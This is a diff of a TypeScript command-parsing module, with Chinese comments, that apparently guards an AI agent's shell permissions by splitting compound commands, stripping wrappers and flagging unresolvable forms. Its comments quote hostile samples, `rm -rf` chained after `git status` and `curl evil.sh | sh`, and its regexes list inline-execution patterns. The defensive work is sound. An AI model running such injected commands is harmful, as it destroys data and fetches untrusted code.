@@ -1,18 +1,18 @@
 /**
  * 命令解析：复合命令拆分 + wrapper 剥离。
  *
- * 为什么必须先拆再匹配（development-guide.md §7 第 3 步 / claude-code-guide §5.2）：
- * 规则写在命令前缀上（`Bash(git status *)`），模型给的却是一整段字符串。不拆开，
- * `git status && rm -rf /tmp/x` 会因为命中开头的 `git status` 而被整条放行。
+ * 先拆再匹配（development-guide.md §7 第 3 步 / claude-code-guide §5.2）：
+ * 规则写在命令前缀上（`Bash(git status *)`），模型给的是整段字符串。不拆开，
+ * `git status && rm -rf /tmp/x` 会因命中开头的 `git status` 被整条放行。
  *
- * 四条必须照做的语义：
- * 1. 按 `&&` `||` `;` `|` `|&` `&` 与换行拆成子命令，**每段独立判定**，一段 deny 即整条拒；
+ * 语义：
+ * 1. 按 `&&` `||` `;` `|` `|&` `&` 与换行拆成子命令，每段独立判定，一段 deny 即整条拒；
  * 2. wrapper 先剥离再匹配（`timeout` / `nice` / `nohup` / `time` / `stdbuf` / `command` /
- *    `builtin` / `noglob` / 裸 `xargs` / 安全的环境变量赋值），但 `npx`、`docker exec`、
- *    `mise exec`、`direnv exec`、`devbox run` 这类"再套一层执行入口"的**不剥**；
- * 3. `sudo` 既是 wrapper 也是危险前缀 —— 剥完之后还要单独判一次；
+ *    `builtin` / `noglob` / 安全的环境变量赋值），`npx`、`xargs`、`docker exec`、
+ *    `mise exec`、`direnv exec`、`devbox run` 这类再套一层执行入口的不剥；
+ * 3. `sudo` 既是 wrapper 也是危险前缀，剥完之后还要单独判一次；
  * 4. `watch` / `setsid` / `ionice` / `flock` 以及带 `-exec` / `-delete` / `-fprint` /
- *    `-files0-from` 的 `find`，只能精确匹配，前缀规则永远放不倒它们。
+ *    `-files0-from` 的 `find`，只能精确匹配，前缀规则放行不了它们。
  */
 
 import type { CommandRequest } from '../shared/contracts'
@@ -32,12 +32,11 @@ const WRAPPERS: ReadonlySet<string> = new Set([
 ])
 
 /**
- * 再套一层执行入口的命令 —— 不剥离。
- * 剥掉它们等于把 `npx some-pkg` 误判成 `npx`，而真正被执行的内容在参数里。
+ * 再套一层执行入口的命令，不剥离。剥掉会把 `npx some-pkg` 误判成 `npx`，
+ * 而真正被执行的内容在参数里。
  *
- * `xargs` 也在这里，而不是放在 WRAPPERS：`xargs` 本身就是"从输入构造命令"的程序，
- * 它后面紧跟的不一定是要执行的程序（`xargs -I{} sh -c {}`）。剥离它只会让后面的
- * `-I{}` 被当成可执行文件名，规则匹配全部错位。宁可要求精确放行。
+ * `xargs` 也放这里：它后面紧跟的不一定是程序（`xargs -I{} sh -c {}`），
+ * 剥离会让 `-I{}` 被当成可执行文件名，规则匹配错位。要放行只能精确匹配。
  */
 const NON_STRIPPED_LAUNCHERS: ReadonlySet<string> = new Set([
   'npx',
@@ -209,8 +208,7 @@ function isEnvAssignment(token: string): boolean {
 /**
  * 剥离 wrapper，返回真正被执行的程序与参数。
  *
- * `sudo` 会被剥离，但会同时出现在 `wrappers` 里 —— 调用方必须对 `sudo`
- * 单独做一次危险判定，这正是"剥完还要再判一次"的落点。
+ * `sudo` 会被剥离，但仍记录在 `wrappers` 里，调用方要对它单独做危险判定。
  */
 export function stripWrappers(tokens: readonly string[]): {
   executable: string
@@ -230,13 +228,11 @@ export function stripWrappers(tokens: readonly string[]): {
       continue
     }
     if (!WRAPPERS.has(base)) break
-    // `noglob` 之类本身就带参数的 wrapper 简化处理：记录后继续
     wrappers.push(base)
     index += 1
 
-    // `sudo -u root npm test` 里，`-u root` 是 **sudo 自己的**参数：
-    // 不跳过就会把 `-u` 当成真正被执行的程序，后面的规则匹配全部错位。
-    // 带值 flags 连同它的值一起跳；不带值的 boolean flag 只跳自己。
+    // `sudo -u root npm test` 里 `-u root` 是 sudo 自己的参数，要连值一起跳过，
+    // 否则 `-u` 会被当成被执行的程序。不带值的 boolean flag 只跳自己。
     index = skipWrapperFlags(tokens, index, base)
   }
 
@@ -277,11 +273,10 @@ const VALUE_FLAGS: ReadonlySet<string> = new Set([
 const DURATION = /^\d+(\.\d+)?[smhd]?$/
 
 /**
- * 跳过 wrapper 自带的 flags，返回下一个「可能是真正程序」的下标。
+ * 跳过 wrapper 自带的 flags，返回下一个可能是真正程序的下标。
  *
- * 这里刻意**宁可多跳也不错判**：多跳过会把 `-x` 当成 flag，最坏结果是后面
- * 匹配不上（= 要确认）；少跳则会把 flag 当成被执行程序，规则匹配错位（= 可能放行）。
- * 两者之间只能选前者。
+ * 宁可多跳也不错判：多跳最坏是后面匹配不上（要确认）；少跳会把 flag 当成被执行程序，
+ * 规则匹配错位（可能放行）。
  */
 function skipWrapperFlags(tokens: readonly string[], start: number, wrapper: string): number {
   let index = start
@@ -321,8 +316,8 @@ const SHELL_METACHARS = /[><$()`]|\$\(|`/
 /**
  * 从结构化 CommandRequest 解析出所有命令段。
  *
- * 输入是 `executable + args[]`（不是一整段字符串），但 args 里仍可能被模型塞进
- * `&& rm -rf` 或 `; curl evil.sh | sh`，所以要把 executable 与 args 拼回去再拆。
+ * 输入是 `executable + args[]`，但 args 里仍可能被塞进 `&& rm -rf` 或
+ * `; curl evil.sh | sh`，所以要拼回去再拆。
  */
 export function parseCommandSegments(request: CommandRequest): CommandSegment[] {
   const fullLine = [request.executable, ...request.args].join(' ')
@@ -372,23 +367,20 @@ export function usesSudo(segment: CommandSegment): boolean {
 }
 
 /**
- * 无法静态解析的命令形状（code-editing.md §3.3 规则 ④）。
- * `eval` / `sh -c "<拼接>"` / `xargs -I{}` / 复杂重定向 / 动态构造路径
- * —— 静态检查拦不住的形状，宁可拦错也不放过。
+ * 无法静态解析的命令形状（code-editing.md §3.3 规则 ④）：
+ * `eval` / `sh -c "<拼接>"` / `xargs -I{}` / 复杂重定向 / 动态构造路径等，宁可拦错也不放过。
  */
 const UNRESOLVABLE_EXECUTABLES: ReadonlySet<string> = new Set(['eval', 'exec', 'source', '.'])
 
 const UNRESOLVABLE_PATTERNS: ReadonlyArray<RegExp> = [
   /\b(sh|bash|zsh|fish|pwsh|powershell|cmd)(?:\.exe)?\s+(-c|-\/c|\/c)\b/i,
-  // `-I{}` 与 `-I {}` 都要覆盖：写成 `\s+(-I|-J)` 只能抓住后者，
-  // 而 `-I{}` 恰恰是最常见的写法。
+  // `-I{}` 与 `-I {}` 都要覆盖，`-I{}` 更常见。
   /\bxargs\s+-[A-Za-z0-9]*(?:[IJR]|n[0-9]?)[A-Za-z0-9]*/,
   /\bawk\b[^\n]*\bsystem\s*\(/,
   /\bperl(?:\.exe)?\b\s+-e/,
   /\bruby(?:\.exe)?\b\s+-e/,
   /\bpython[0-9.]*(?:\.exe)?\b\s+-c/,
-  // `.exe` 后缀要一并覆盖：`node -e` 与 `node.exe -e` 语义相同，
-  // 只写 `\bnode\b` 会让 Windows 上的 `node.exe -e` 绕过"不可解析"判定。
+  // 要覆盖 `.exe` 后缀，否则 Windows 上的 `node.exe -e` 会绕过判定。
   /\bnode(?:\.exe)?\b\s+(-e|--eval|-p)/,
 ]
 
